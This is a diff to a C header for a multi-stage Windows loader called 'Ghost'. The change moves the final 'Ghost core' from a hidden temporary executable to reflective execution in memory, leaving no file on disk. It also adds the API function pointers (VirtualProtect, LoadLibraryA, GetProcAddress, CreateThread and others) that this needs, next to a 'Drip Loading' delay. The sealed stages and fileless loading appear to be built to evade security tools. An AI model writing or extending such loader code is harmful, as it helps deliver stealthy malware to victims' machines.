@@ -1,7 +1,8 @@
 /*
  * Shared wire/layout contract for the native Ghost chain:
  *   Stage-0 (native Windows PE) -> sealed Stage-1 (native PE image mapped in
- *   memory, W^X) -> sealed Go Ghost core (staged to a hidden temp executable).
+ *   memory, W^X) -> sealed Ghost core reflectively mapped and executed in
+ *   memory (no temporary executable on disk).
  *
  * All integers are little-endian; structs are packed so the Go builder
  * (internal/ghostbuild) and the C loader agree byte-for-byte.
@@ -65,8 +66,16 @@ typedef struct ghost_stage1_api {
     BOOL (*MoveFileExW)(LPCWSTR, LPCWSTR, DWORD);
     BOOL (*CreateProcessW)(LPCWSTR, LPWSTR, LPSECURITY_ATTRIBUTES, LPSECURITY_ATTRIBUTES, BOOL, DWORD, LPVOID, LPCWSTR, LPSTARTUPINFOW, LPPROCESS_INFORMATION);
     DWORD (*GetLastError)(void);
-    /* Added for Drip Loading: delays between chunked core writes. */
+    /* Added for Drip Loading: delays between chunked writes. */
     void (*Sleep)(DWORD);
+    /* Added for pure-memory reflective PE loading of the Ghost core. */
+    BOOL (*VirtualProtect)(LPVOID, SIZE_T, DWORD, PDWORD);
+    BOOL (*FlushInstructionCache)(HANDLE, LPCVOID, SIZE_T);
+    HMODULE (*LoadLibraryA)(LPCSTR);
+    FARPROC (*GetProcAddress)(HMODULE, LPCSTR);
+    HANDLE (*CreateThread)(LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
+    HANDLE (*GetCurrentProcess)(void);
+    SIZE_T (*VirtualQuery)(LPCVOID, PMEMORY_BASIC_INFORMATION, SIZE_T);
 } ghost_stage1_api_t;
 
 typedef struct ghost_stage1_request {
